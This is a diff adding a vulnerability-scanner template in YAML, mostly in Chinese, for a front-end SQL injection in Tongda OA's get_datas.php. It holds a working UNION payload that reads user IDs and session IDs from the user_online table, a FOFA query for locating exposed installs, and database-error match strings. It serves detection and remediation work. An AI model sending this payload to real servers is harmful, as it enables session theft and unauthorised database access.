@@ -1,0 +1,139 @@
+Id:
+VulnIde: 'vuln-Tss-5276'
+Name: '通达OA get_datas.php前台sql注入'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/general/reportshop/utils/get_datas.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/70.0.3538.77 Safari/537.36
+    PostData: |-
+      USER_ID=OfficeTask&PASSWORD=&col=1,1&tab=5 where 1={`\='` 1} union (select uid,sid from user_online where 1\={`=` 1})-- '1**
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】通达OA get_datas.php前台sql注入
+  
+  【复现要点（语料节选）】
+  %3Ch2%3E通达OA get_datas.php前台sql注入%3C/h2%3E
+  %3Ch2%3Efofa%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eapp="TDXK-通达OA"
+  %3C/pre%3E
+  %3Ch2%3EPOC%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /general/reportshop/utils/get_datas.php HTTP/1.1
+  Host: {{HostName}}
+  Accept-Encoding: gzip, deflate
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/70.0.3538.77 Safari/537.36
+  Content-Length: 2
+  USER_ID=OfficeTask&PASSWORD=&col=1,1&tab=5 where 1={`\='` 1} union (select uid,sid from user_online where 1\={`=` 1})-- '1**
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="https://github.com/wy876/POC/assets/139549762/55ba1ee3-215b-4fd2-8c0c-0694a20f6bfd" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="https://github.com/wy876/POC/assets/139549762/3d0399a3-9fe9-46d9-b725-12acb84d422c" alt="image"%3E%3C/p%3E
+  %3Ch2%3E漏洞来源%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttps://forum.butian.net/share/278
+  %3C/pre%3E
+  ## 通达OA get_datas.php前台sql注入
+  ##  fofa
+  ```
+  app="TDXK-通达OA"
+  ```
+  ## POC
+  ```
+  POST /general/reportshop/utils/get_datas.php HTTP/1.1
+  Host: {{HostName}}
+  Accept-Encoding: gzip, deflate
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-8624）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108624
+  https://github.com/wy876/POC/assets/139549762/55ba1ee3-215b-4fd2-8c0c-0694a20f6bfd
+  https://github.com/wy876/POC/assets/139549762/3d0399a3-9fe9-46d9-b725-12acb84d422c
+  https://forum.butian.net/share/278
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 通达OA get_datas.php前台sql注入
+    Description: |
+      【语料描述】通达OA get_datas.php前台sql注入
+      
+      【复现要点（语料节选）】
+      %3Ch2%3E通达OA get_datas.php前台sql注入%3C/h2%3E
+      %3Ch2%3Efofa%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eapp="TDXK-通达OA"
+      %3C/pre%3E
+      %3Ch2%3EPOC%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /general/reportshop/utils/get_datas.php HTTP/1.1
+      Host: {{HostName}}
+      Accept-Encoding: gzip, deflate
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/70.0.3538.77 Safari/537.36
+      Content-Length: 2
+      USER_ID=OfficeTask&PASSWORD=&col=1,1&tab=5 where 1={`\='` 1} union (select uid,sid from user_online where 1\={`=` 1})-- '1**
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="https://github.com/wy876/POC/assets/139549762/55ba1ee3-215b-4fd2-8c0c-0694a20f6bfd" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="https://github.com/wy876/POC/assets/139549762/3d0399a3-9fe9-46d9-b725-12acb84d422c" alt="image"%3E%3C/p%3E
+      %3Ch2%3E漏洞来源%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttps://forum.butian.net/share/278
+      %3C/pre%3E
+      ## 通达OA get_datas.php前台sql注入
+      ##  fofa
+      ```
+      app="TDXK-通达OA"
+      ```
+      ## POC
+      ```
+      POST /general/reportshop/utils/get_datas.php HTTP/1.1
+      Host: {{HostName}}
+      Accept-Encoding: gzip, deflate
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-8624）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-8624)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-8624). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
